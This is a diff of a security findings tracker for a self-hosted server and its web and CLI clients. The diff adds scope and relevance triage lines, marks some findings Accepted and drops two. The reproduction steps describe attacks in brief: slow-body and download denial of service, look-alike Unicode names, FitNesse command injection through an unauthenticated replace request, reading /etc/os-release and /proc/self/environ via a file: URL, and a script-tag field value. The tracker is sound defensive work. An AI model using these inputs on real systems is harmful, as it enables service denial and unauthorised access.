-- Status: Open. code: Containerfile still has chown -R eds:eds /app and a base image by tag; round-4 ops confirmed the jar is writable (touch /app/eds.jar)
+- Status: Accepted (small groups: operations, parked). code: Containerfile still has chown -R eds:eds /app and a base image by tag; round-4 ops confirmed the jar is writable (touch /app/eds.jar)
+- Scope: Ops
+- Relevance: Accept: container hardening; operations not yet discussed
 - Where: accessories/podman/Containerfile
 - Reproduction: Inside the container the runtime user can rewrite /app/eds.jar.
 - To close it: Jar root-owned 444, --cap-drop=ALL, no-new-privileges, read-only root, base image pinned by digest
@@ -744,7 +917,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS-5 / R2-OPS-8: Supply chain gaps: no Go vulnerability scan, no Maven wrapper checksum, unverified Node download, CI actions not pinned
 
 - Severity: Low; CONFIRMED
-- Status: Open (parked fix). code: build.yml still has permissions: commented and actions by tag (@v4, @v0, @v6); round-4 ops: govulncheck finds 11 reachable standard-library advisories with go1.26.8, no Go scan or toolchain pin
+- Status: Accepted (small groups: build tooling only). code: build.yml still has permissions: commented and actions by tag (@v4, @v0, @v6); round-4 ops: govulncheck finds 11 reachable standard-library advisories with go1.26.8, no Go scan or toolchain pin
+- Scope: Ops
+- Relevance: Accept: build and CI tooling only
 - Where: .github/workflows/build.yml, eds-cli/go.mod, mvnw
 - Reproduction: n/a (configuration review): CI and build use unpinned actions and no Go scan.
 - To close it: permissions contents: read, actions pinned by SHA, govulncheck and a toolchain line, wrapper checksum, verified Node archive
@@ -753,7 +928,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### OPS-6: Failed logins, locks and busy answers leave no audit trail
 
 - Severity: Low; CONFIRMED
-- Status: Open. code: no log of a refused credential check or a lock in AuthAttempts/LoginDelay (only an aggregate busy WARN in PassphraseLimit); rounds 3 and 4 ops: known open
+- Status: Accepted (small groups: operations, parked). code: no log of a refused credential check or a lock in AuthAttempts/LoginDelay (only an aggregate busy WARN in PassphraseLimit); rounds 3 and 4 ops: known open
+- Scope: Backend
+- Relevance: Accept: an audit log helps an operator who reads logs; operations not yet discussed
 - Where: services/CommonService.runRequest, managers/AuthAttempts.java, LoginDelay.java
 - Reproduction: A refused login is logged only as INFO "completed in N ms", with no name, source or result.
 - To close it: Log outcome, hashed account, source and lock state of every refused credential check at WARN, rate-limited
@@ -762,6 +939,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED
 - Status: Open. Not verified in detail: round-4 ops lists OPS-7 in general as known open; the three RUNNING.md points were not re-checked line by line
+- Scope: Docs
+- Relevance: Fix if cheap: update RUNNING.md
 - Where: RUNNING.md
 - Reproduction: RUNNING.md said passphrases are never taken from a flag or environment variable while the invitation link and TOLK_KDF_ITERATIONS were.
 - To close it: Add the points to RUNNING.md (lock off by default, proxy rate limit, claim) or fix the behaviour
@@ -770,6 +949,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by b4007a18
 - Status: Partly (1d4bc290); rest: AUTHZ4-7. round-3 authz/blackbox re-attack: partly, spaces closed but invisible marks and variation selectors remain: AUTHZ3-2 (same as BLACKBOX3-2)
+- Scope: Backend
+- Relevance: Fix if cheap: left: AUTHZ4-7; fix there
 - Where: eds-api/.../requests/AbstractRequest.java (checkName, normalisedName, isForbiddenInName)
 - Reproduction: inviteMember with newAccountName 'alice' plus U+00A0 (or U+2007, U+202F, an inner NBSP) next to an existing 'alice': accepted.
 - To close it: Refuse or strip all Character.isSpaceChar code points at the ends and every space but U+0020 inside; consider NFKC.
@@ -779,6 +960,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by 95e790fe
 - Status: Partly (974b6000); rest: HTTP4-4. round-3 http re-attack: broken from another angle (never-reading client reconnecting every 58 s keeps all places): HTTP3-2
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of downloads by Members, no data loss; rest (HTTP4-4) closes with the topic 'Simple source-independent limits on slow bodies and downloads'
 - Where: eds-core/.../stream/ContentStreamer.java, WriteDeadline.java, StreamLimit.java
 - Reproduction: Three Members open 6+6+4 downloads of a large object and read 128 KiB every 5 s: all 16 stone places stay taken and any new download gets 503.
 - To close it: Minimum throughput per download and a total deadline, places per source as well as per Member.
@@ -788,6 +971,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 29a3af17
 - Status: Partly (5c45a011); rest: see details. round-3 http re-attack: partly held, the hold attack fails but a churn flood from 256 sources still evicts some real AUTHs (no later id); round-3 blackbox: held; round-4 not re-run
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of the live channel by many outside sources, no data loss; with the topic 'Simple source-independent limits on slow bodies and downloads': stone-wide cap and deadline instead of per-source shares
 - Where: eds-core/.../socket/PreAuthSlots.java (eviction rule); SocketHub.java
 - Reproduction: From 256 addresses keep one WebSocket open without AUTH each and reopen every 4 s: a real user's socket is closed 'Too many connections wait for AUTH'.
 - To close it: Take AUTH in the upgrade request, or evict the oldest waiting connection globally when full; key IPv6 sources wider.
@@ -796,6 +981,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Open. round-3 http: owner question, not re-reported; the owner backlog lists it undecided
+- Scope: Backend
+- Relevance: Owner decision: question: report not ready while the stone is locked? Now: ready
 - Where: eds-core/.../EDSHealthCheck.java (settings.isReady only); RUNNING.md readiness
 - Reproduction: Start a stone with accounts and no MasterKey source; GET /q/health on the management port answers UP 'EDS is ready' while requests answer 'EDS is locked'.
 - To close it: Report DOWN (or a separate locked check) while the MasterKey is not loaded.
@@ -805,6 +992,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by b6fbd159
 - Status: Accepted. round-3 crypto: 'as decided', data: 'changed as designed' (bad rows named, others sealed, no take-over until repaired, documented); one bad row still holds it off
+- Scope: Backend
+- Relevance: Accept: a failing row needs a damaged database; the take-over waits and names the row
 - Where: eds-core/.../managers/MasterKeyRotationManager.java (rewrap, stale)
 - Reproduction: Damage one trustee row's binding during a replacement: the job stops with 'Tag mismatch' every minute and never finishes.
 - To close it: Count and log failing rows, set them aside and let the operator finish knowingly; do not loop.
@@ -813,6 +1002,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; SUSPECTED; caused by f9ed7aa8
 - Status: Open. round-3 and round-4 data: unchanged, not reported again; code at feature/refactor: RowResealer.requested() has no one-shot guard
+- Scope: Backend
+- Relevance: Fix if cheap: a left-set flag would reseal what a database writer changed; make EDS_RESEAL_ON_START one-shot (a value naming the start, refused a second time)
 - Where: eds-core/.../ManagementBean.java (loadMasterKey); model/RowResealer.java (requested)
 - Reproduction: Leave EDS_RESEAL_ON_START set in the deployment, change rows with SQL, wait for a restart: the changes are resealed with only WARN lines.
 - To close it: Require a value naming the start (nonce stored in a sealed setting after use), refuse to run twice with the same value.
@@ -821,6 +1012,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED
 - Status: Partly (f4b07f46); rest: OPS4-5. round-3 ops re-attack: mostly held (-lh, login for edit/test), partly broken: replace responder writes without auth (OPS3-2); round-4 ops: OPS-2 held
+- Scope: Ops
+- Relevance: Accept: left: OPS4-5 (FitNesse saveAccount); developer tooling only
 - Where: eds.sh (fitnesse start: java -jar fitnesse-standalone.jar -p); RUNNING.md FitNesse section
 - Reproduction: From the LAN save a FitNesse page defining COMMAND_PATTERN, mark it a test and GET ?test: the command runs as the developer.
 - To close it: Bind to loopback, require authentication, prefer command mode for suites, warn in RUNNING.md.
@@ -829,6 +1022,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 04298471; 69635fff; b6fbd159; a847470b
 - Status: Partly (9d98cab1, c9d08bc1, 9a5abdd2); rest: see details. no re-attack in rounds 3/4; code at feature/refactor: template, README, Tolk text, 'never changed' fixed, but ClaimCode.java banner still says 'kept in memory only' while it goes to eds.log; no later id
+- Scope: Docs
+- Relevance: Fix if cheap: update the texts; the claim banner in ClaimCode.java (Backend) says 'kept in memory only' while it goes to eds.log
 - Where: eds-core/.../managers/ClaimCode.java (banner); podman/stone (template); RUNNING.md; release/README.txt; Tolk account.go
 - Reproduction: Compare the claim banner in eds.log ('kept in memory only'), the stone settings template, RUNNING.md Network Exposure, release README and Tolk's 'nobody can recover it' with the code.
 - To close it: Update the texts; say the claim code is in the log file and point it out in log shipping notes.
@@ -837,6 +1032,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Partly (c03b7113, 469d6148); rest: AUTHZ4-7, BLACKBOX4-6. round-4 re-attack: partly, listed code points refused but U+2D7F, U+1BC9D and alternating mark stacks remain (AUTHZ4-7)
+- Scope: Backend
+- Relevance: Fix if cheap: left: AUTHZ4-7 and BLACKBOX4-6; fix there
 - Where: eds-api/.../requests/AbstractRequest.java (isPlainAccountName, isForbiddenInName)
 - Reproduction: Rename the own account to alice+U+FE0E (or invite alic+U+034F+e); the stone accepts it and the member list shows two names rendering as alice.
 - To close it: Refuse every Default_Ignorable_Code_Point and marks without a visible base, or keep a UTS #39 skeleton and refuse colliding names
@@ -847,6 +1044,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by 974b6000
 - Status: Partly (3e24b752); rest: HTTP4-4. round-4 re-attack: partly, from one source the fair share revokes but spread over 16 sources the victim gets 503 (HTTP4-4, same as BLACKBOX4-1)
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of downloads by Members, no data loss; rest (HTTP4-4) closes with the topic 'Simple source-independent limits on slow bodies and downloads'
 - Where: eds-core/.../stream/StreamLimit.java, ContentStreamer.java, RateFloor.java; DataService.java
 - Reproduction: Three Members open 6+6+4 downloads of a large object without reading, close and re-ask every 58 s; the Stone Administrator gets 503 on every download.
 - To close it: Count places per source and Member with history, a short first-byte grace, and a queue for freed places
@@ -857,6 +1056,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 55baa707
 - Status: Partly (67a1c5f3); rest: HTTP4-7. round-4 re-attack: held for the text of /members/login; the HTTP statuses and the budget case are HTTP4-7
+- Scope: Backend
+- Relevance: Fix if cheap: left: HTTP4-7; fix there
 - Where: eds-core/.../services/openapi/ReturnCodeCauses.java, OperationDocumenter.java; openapi.json
 - Reproduction: Send 30 parallel wrong logins for one name from one address; 22 are answered 503 although /members/login lists no 503 in openapi.json.
 - To close it: Add SERVICE_BUSY to every operation that checks a passphrase and name the login delay in its cause
@@ -867,6 +1068,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 00ae132a
 - Status: Partly (d106c886); rest: DATA4-1. round-4 re-attack: held for the upload, broken for the neighbouring rotation end (DATA4-1); the fix itself caused DATA4-2 and DATA4-3
+- Scope: Backend
+- Relevance: Fix if cheap: left: DATA4-1; fix there
 - Where: eds-core/.../managers/UploadDataManager.java; AbstractManager.java (confirmTrustee); ProcessCircleManager.java (deleteCircle)
 - Reproduction: Bob streams a slow PUT /data/{id}/content; Alice deletes the Circle 2 s later; PostgreSQL reports deadlock 40P01 (H2 refuses the delete).
 - To close it: Take locks in one order: delete locks the content rows before Trustee rows, or the upload holds its Trustee row first
@@ -877,6 +1080,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; SUSPECTED; caused by c9d08bc1
 - Status: Partly (bc4f9a69); rest: AUTHZ4-8. round-4 re-attack: PARTLY, dialogs clear on close and no preselect, but the timer fails without focus and other secrets are not covered (RUNE4-3, also AUTHZ4-8)
+- Scope: Rune
+- Relevance: Fix if cheap: left: AUTHZ4-8; fix there
 - Where: eds-quarkus/src/main/webui/src/components/recovery-code-dialog.ts; keys-dialog.ts
 - Reproduction: Press Copy in the recovery-code dialog and close it; the code stays in the clipboard and its history.
 - To close it: Prefer print/download; clear the clipboard on close if it still holds the code; don't preselect the field
@@ -886,6 +1091,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by f4b07f46 (partial)
 - Status: Partly (e96ce24a); rest: OPS4-5. round-4 re-attack: held for page writers (replace etc. 404), partly: saveAccount still writes without login (OPS4-5)
+- Scope: Ops
+- Relevance: Accept: left: OPS4-5; developer tooling only
 - Where: eds.sh (fitnesse start); eds-testing/FitNesseRoot properties; RUNNING.md
 - Reproduction: With FitNesse started as eds.sh does, GET /EDS?responder=replace&replacementString=<!define COMMAND_PATTERN ...> without credentials; the page is changed (200).
 - To close it: Run suites in command mode, disable or gate every state-changing responder, add CSRF protection, document loopback-only use
@@ -896,6 +1103,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Partly (443e12de); rest: AUTHZ4-5. round-4 re-attack: partly, invisible characters and zig-zags refused, separators and doubled parts with a separator pass (BLACKBOX4-2, same as AUTHZ4-5)
+- Scope: Backend
+- Relevance: Fix if cheap: left: AUTHZ4-5; fix there
 - Where: eds-core/.../jce/EntropyVerifier.java; RUNNING.md (passphrase floor)
 - Reproduction: createMember with password interleaved with CGJ, or 1q2w3e4r5t6y7u8i9o0p, is accepted.
 - To close it: Drop Cf/Mn/default-ignorable and NFKC-fold before measuring; detect two-row keyboard walks or check a breach list
@@ -906,25 +1115,20 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED
 - Status: Partly (69da6e0b); rest: BLACKBOX4-3. round-4 re-attack: held for /etc/os-release, /etc/passwd, 0644 copies; broken for /proc/self/environ (BLACKBOX4-3)
+- Scope: Backend
+- Relevance: Accept: left: BLACKBOX4-3; only the operator with the claim code names the source
 - Where: eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKeyFileMode.java
 - Reproduction: On a fresh stone with a claim code, POST /masterKey with url file:///etc/os-release; answered 200 MasterKey unlocked.
 - To close it: Refuse a request-named file: source readable by group or others, and/or low-entropy text sources
 - Owner decision: pseudo-filesystem/ownership refusals also for the starting source; exposed starting file only warns
 - Fix reviewed on iteration/round-2: 42796025 (F3 review: /proc/self/environ link refused)
 
-### AUTHZ4-1: A Trustee row added while the Member rotates their keys is wrapped to the old keys: the Circle stays unreadable and every later key rotation fails
-
-- Severity: Medium; CONFIRMED; caused by independent (missed by the lock-order pass of d106c886)
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626); feature/refactor has no Member hold before the Circle lock in addTrustee
-- Where: eds-core/.../managers/ProcessTrusteeManager.java:100-124; ProcessMemberManager.java:718-751 rekeyMember
-- Reproduction: Carol runs POST /members/rotateKeys; 0.4 s into it alice (Circle ADMIN) adds carol as Trustee; carol's read of the Circle and every later rotateKeys answer 591.
-- To close it: Hold the target Member row FOR SHARE before the Circle lock in addTrustee/addToCircle/createCircle-for-owner, or let rekeyMember re-read the Trustee rows after the Circle locks
-- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed, 24 timed races held)
-
 ### AUTHZ4-2: A WRITE Member adds calendar entries for other people and room-wide days off: the stone checks only the kind, Rune places every entry by the people named in it
 
 - Severity: Medium; CONFIRMED; caused by independent (calendar permissions of round 2)
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (57d7c494, 217864b7); feature/refactor Rune still places an event by its For list
+- Status: Accepted (small groups: needs a hostile Member writing entries by hand). round-4 fix only on iteration/round-2 (57d7c494, 217864b7); feature/refactor Rune still places an event by its For list
+- Scope: Rune
+- Relevance: Accept: needs a Member crafting entries outside Rune's form; Rune shows them, the stone checks the kind
 - Where: webui/src/features/calendar-kinds.ts; components/calendar-pane.ts:861-917; FeatureManager.java:389-395
 - Reproduction: bob (WRITE) posts a calendar entry of kind event whose ICS names X-EDS-FOR alice,carol and X-EDS-DAY off: 200, shown in their columns and as a room day off.
 - To close it: In Rune and Tolk show an event only in its author's column without day off (or expose a plain for-others flag to the stone)
@@ -934,6 +1138,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by c03b7113
 - Status: Open (parked fix). code at feature/refactor: ProcessMemberManager:124 still processes INVITATION for any action; fix only on iteration/round-2
+- Scope: Backend
+- Relevance: Fix if cheap: an invitee stores unchecked fields; accept INVITATION only with UPDATE in ProcessMemberRequest.validate
 - Where: ProcessMemberManager.java:124-130; eds-api/.../requests/ProcessMemberRequest.java:404-441
 - Reproduction: POST /members/login (or logout, invalidate) with credentialType INVITATION, a bidi/NUL display name, publicKey <script> and a 70000-byte vault: 200 and stored as given.
 - To close it: Accept INVITATION only with UPDATE in ProcessMemberRequest.validate, or validate every INVITATION request as an update
@@ -943,6 +1149,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by independent (placeFor of d106c886 kept the second admission inside the place)
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d); the delay key is still String.trim based at feature/refactor
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of logins by an outsider, no data loss; key the login delay by the normalised lookup form
 - Where: AbstractManager.java:251-255, 1374-1385; LoginDelay.java:299-301
 - Reproduction: Make alice's delay long, then send logins for alice+NBSP from the same source: each holds a passphrase place ~4.8 s and the admin's right login gets 503 busy.
 - To close it: Key the delay by the normalised lookup form, or admit the stored name before taking the place
@@ -952,6 +1160,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by independent (bypasses the keyboard-walk pricing of 443e12de)
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6, e6ea413c)
+- Scope: Backend
+- Relevance: Fix if cheap: a weak passphrase which passes the floor weakens the offline protection against a database reader; estimate also with a recurring separator removed and take the minimum (Tolk's port follows, Tolk scope)
 - Where: eds-core/.../jce/EntropyVerifier.java:336-448; eds-cli/internal/strength/strength.go:227-281
 - Reproduction: createMember with passphrase "1 2 3 4 5 6 7 8 9" or "p a s s w o r d 1": 200 (92 and 75 bits estimated).
 - To close it: Also estimate with a recurring separator removed and NFKC/marks folded, take the minimum; keep the Go port in step with shared vectors
@@ -960,7 +1170,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### AUTHZ4-6 / OPS4-6: Tolk's estimator port and the stone disagree on marks added in Unicode 16
 
 - Severity: Low; CONFIRMED
-- Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6, fixed Unicode table)
+- Status: Accepted (small groups: tooling only, exotic marks). round-4 fix only on iteration/round-2 (14d3e6b6, fixed Unicode table)
+- Scope: Tolk
+- Relevance: Accept: Tolk's port only, exotic Unicode 16 marks; tooling only
 - Where: EntropyVerifier.java:722-737; eds-cli/internal/strength/strength.go:586-611
 - Reproduction: kqzvmxjwbtrfh with U+10D69 after each letter: Java 61.11 bits (refused), Go 152.31 bits (accepted).
 - To close it: One fixed Unicode table for both, or refuse code points unassigned in either; shared test vector
@@ -970,6 +1182,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by c03b7113 (incomplete)
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d)
+- Scope: Backend
+- Relevance: Fix if cheap: look-alike account names need a hostile Member; add U+2D7F and U+1BC9D-1BC9E to the invisible list and limit marks per base
 - Where: eds-api/.../common/NameRule.java:84-91, isAccountMark
 - Reproduction: inviteMember with newAccountName alice+U+2D7F, alice+U+1BC9D or a+20 alternating marks: 200.
 - To close it: Add U+2D7F and U+1BC9D-1BC9E to the invisible list; limit marks per base character; UTS #39 skeleton
@@ -980,6 +1194,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; SUSPECTED; caused by bc4f9a69
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd, b211b314)
+- Scope: Rune
+- Relevance: Fix if cheap: clear only if the clipboard still holds the code, retry on focus
 - Where: webui/src/secret-clipboard.ts clear; components/recovery-code-dialog.ts
 - Reproduction: Copy the recovery code and switch to another app; after 60 s writeText('') is refused without focus and the code stays on the clipboard.
 - To close it: Retry on focus/visibilitychange while copied; clear only if readText still equals the secret; word the UI as tries to empty
@@ -989,6 +1205,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 7a1f7b34
 - Status: Open (parked fix). code at feature/refactor: access.go:126 "It is still read", only a warning at :136
+- Scope: Tolk
+- Relevance: Owner decision: question: Tolk refuses an exposed TOLK_PASSPHRASE_FILE without an override? Now: warns and reads it
 - Where: eds-cli/internal/service/access.go:106-137
 - Reproduction: chmod 644 the TOLK_PASSPHRASE_FILE and run tolk: a warning is printed and the file is used.
 - To close it: Refuse when mode & 0o077 != 0 unless an explicit override is set
@@ -999,25 +1217,20 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; SUSPECTED
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6)
+- Scope: Backend
+- Relevance: Owner decision: question: dense scripts priced at 10 bits a symbol and the 15 code point floor? Now: a 12-hanzi passphrase is refused
 - Where: EntropyVerifier.java:367, 650-663
 - Reproduction: A random 12-hanzi passphrase (~150 bits) is refused as too short.
 - To close it: Document it, or weight the length by script
 - Owner decision: dense scripts cost 10 bits per symbol, false refusals near the floor (the owner backlog)
 - Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2 review: closed; cheap dense patterns F2-2 fixed by e6ea413c)
 
-### CRYPTO4-1: Circle names (and Data Object names) are not sealed: a database writer swaps two Circle names and a Member posts private content into the other Circle
-
-- Severity: Low; CONFIRMED
-- Status: Open (parked fix). code at feature/refactor: CircleEntity.sealFields covers external id and rotate due only
-- Where: eds-core/.../model/entities/CircleEntity.java:150-154; MetadataEntity (no seal)
-- Reproduction: As database writer swap the names of bob-room and work-with-carol; bob adds diary.txt to "bob-room" and carol reads it, no integrity error.
-- To close it: Cover eds_circles.name and avatar in the Circle seal; seal Data Object names or state why not
-- Fix reviewed on iteration/round-2: 61d72185 (F3 review: closed, swaps give 592)
-
 ### CRYPTO4-2 / BLACKBOX4-11: The docs still say that display names and avatars are not sealed, and RUNNING.md's list of sealed columns misses the names
 
 - Severity: Info; CONFIRMED; caused by 1f798093, 469d6148
 - Status: Open (parked fix). code at feature/refactor: SECURITY.md:1753 still lists "display names, avatars" as changeable
+- Scope: Docs
+- Relevance: Fix if cheap: update SECURITY.md and RUNNING.md
 - Where: accessories/design/SECURITY.md:1750; RUNNING.md:328-329
 - Reproduction: update eds_members set display_name='admin' where name='carol' as RUNNING.md allows: members list 592 and carol's login 401.
 - To close it: Remove "display names, avatars" from SECURITY.md and add name, display_name, avatar to RUNNING.md's sealed list
@@ -1027,6 +1240,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Info; CONFIRMED; caused by 69da6e0b
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Scope: Backend
+- Relevance: Fix if cheap: contract text of the login; one sentence and openapi.json
 - Where: eds-core/.../openapi/operations/members.md:81; eds-api/.../openapi.json:8467
 - Reproduction: Read the login operation text against ProcessMemberManager (claim only for LOGIN): another request with the claim code is answered as an unknown account.
 - To close it: Say "a login or the MasterKey request (no other request)" and regenerate openapi.json
@@ -1036,6 +1251,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: High; CONFIRMED; caused by 996f91e0
 - Status: Open (parked fix). code at feature/refactor: BodyReceiver PER_SOURCE 32 and one budget for all sources; fix only on iteration/round-2
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of service by an outside flood, no data loss; closes with the topic 'Simple source-independent limits on slow bodies and downloads' (whole-body deadline, size classes, stone-wide budget)
 - Where: eds-quarkus/.../BodyReceiver.java:96-124, 243-271; BodyGate.java take
 - Reproduction: From one address hold 10 login bodies of Content-Length 16 MiB, sent all but 64 KiB, then silent: every other source's login answers 503 for ~8.5 min.
 - To close it: Per-source share of the budget, revoke the largest body of the source holding most, pace from the last byte or a whole-body deadline
@@ -1045,6 +1262,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: High; CONFIRMED; caused by ef28b7c4, 996f91e0
 - Status: Open (parked fix). code at feature/refactor: PER_SOURCE 32 with renewable 10 s grace; the owner backlog topic 5 parks the body-slot design (T5-1 shows it via nginx)
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of service behind an untrusted proxy, no data loss; closes with the topic 'Simple source-independent limits on slow bodies and downloads' (no renewable grace); the trusted-proxy default stays an owner decision; the Caddy part is Ops
 - Where: BodyReceiver.java:92-96; BodyGate.java start; SourceFilter/TrustedProxies; stone Caddy template
 - Reproduction: Through a streaming proxy keep 32 login bodies of Content-Length 100 open with one byte each, renewed every 8 s: the other clients' bodies get 503.
 - To close it: Buffer non-upload bodies in the Caddy example, tell the shared body places in the docs, no fresh grace for renewals
@@ -1055,6 +1274,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by 996f91e0
 - Status: Partly (e42c5585, 6cdf603a); rest: see details. topic5 review: 1100m now only on the GET/PUT content location, 17m elsewhere; rest F1-4: 17 MiB per connection still spooled, no limit_conn at feature/refactor
+- Scope: Ops
+- Relevance: Accept: left: 17 MiB per connection still spooled, no limit_conn in the nginx template; proxy template, operations not yet discussed
 - Where: accessories/podman/stone helpProxy (nginx server block)
 - Reproduction: POST /api/v1/members/login through the nginx template with Content-Length 1153433600: nginx writes it to client_temp before the stone's 413.
 - To close it: client_max_body_size 17m in location / and 1100m only for the content upload; client_body_timeout and limit_conn per address
@@ -1064,6 +1285,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED; caused by 3e24b752
 - Status: Open (parked fix). code at feature/refactor: StreamLimit compares Members only within the asker's source
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of downloads by Members over many addresses, no data loss; closes with the topic 'Simple source-independent limits on slow bodies and downloads' (per-download total deadline and pace floor, stone-wide cap, no per-source shares)
 - Where: eds-core/.../stream/StreamLimit.java:253-266, 330-345 fairShare; TrustedProxies key
 - Reproduction: Three Members hold 16 never-read downloads, one from each of 16 addresses: the admin's download from another source gets 503 10/10.
 - To close it: Compare Members stone-wide when no source holds two more; IPv6 /56 or /48 key for this limit
@@ -1074,6 +1297,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 4afcf2c6
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (78d4315d, fa65b8d9)
+- Scope: Backend
+- Relevance: Fix if cheap: log noise in normal use; log client aborts at DEBUG without a reference
 - Where: eds-core/.../services/FailureMapper.java:66-69; CommonService.java:206-208
 - Reproduction: Open GET /data/<id>/content and close after the first bytes in a loop: 200 aborts give 34 ERROR entries with stack (~229 KB of log).
 - To close it: Treat client aborts and response-stream IOExceptions as the client's: DEBUG or a summary, no reference
@@ -1083,6 +1308,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 3e24b752
 - Status: Open (parked fix). code at feature/refactor: UploadDataManager:264 still VERIFICATION_WARNING + rootMessage
+- Scope: Backend
+- Relevance: Fix if cheap: wrong answer text; map a revoked place to SERVICE_BUSY
 - Where: eds-core/.../managers/UploadDataManager.java:263-265, 334-341
 - Reproduction: 16 uploads hold every place from one source; a download from another source revokes the slowest, which is answered 406 "...rolled back: null".
 - To close it: Map a revoked place to SERVICE_BUSY with StreamLimit.REVOKED; never pass a null or foreign root message
@@ -1092,6 +1319,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 996f91e0, 4afcf2c6
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (78d4315d, fa65b8d9)
+- Scope: Backend
+- Relevance: Fix if cheap: API contract: document 408/411/413/503 with matching return codes, map ConstraintViolationException
 - Where: BodyReceiver.java:268-269; BodyLimit.java:165-167; FailureMapper; openapi.json
 - Reproduction: Send a slow body (HTTP 408, returnCode 406), a chunked body (411, 406), or POST /members/login with body null (400 naming login.arg0).
 - To close it: Document 408/411/413/503, matching return codes, name the stone-wide budget, map ConstraintViolationException to an EDS answer
@@ -1100,7 +1329,9 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 ### HTTP4-8: TLS 1.2 still offers CBC suites with SHA-1 MACs
 
 - Severity: Info; CONFIRMED
-- Status: Open (parked fix). code at feature/refactor: no quarkus.http.ssl.cipher-suites in application.properties
+- Status: Accepted (small groups: TLS configuration, parked). code at feature/refactor: no quarkus.http.ssl.cipher-suites in application.properties
+- Scope: Ops
+- Relevance: Accept: TLS configuration, operations not yet discussed; CBC-SHA1 suites are not practically broken
 - Where: eds-quarkus/src/main/resources/application.properties (no cipher-suites)
 - Reproduction: openssl s_client -tls1_2 -cipher ECDHE-RSA-AES128-SHA against the TLS stone: handshake succeeds.
 - To close it: Set quarkus.http.ssl.cipher-suites to ECDHE AEAD suites and TLS 1.3, or document proxy TLS termination
@@ -1110,6 +1341,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Low; CONFIRMED; caused by 00ae132a
 - Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626)
+- Scope: Backend
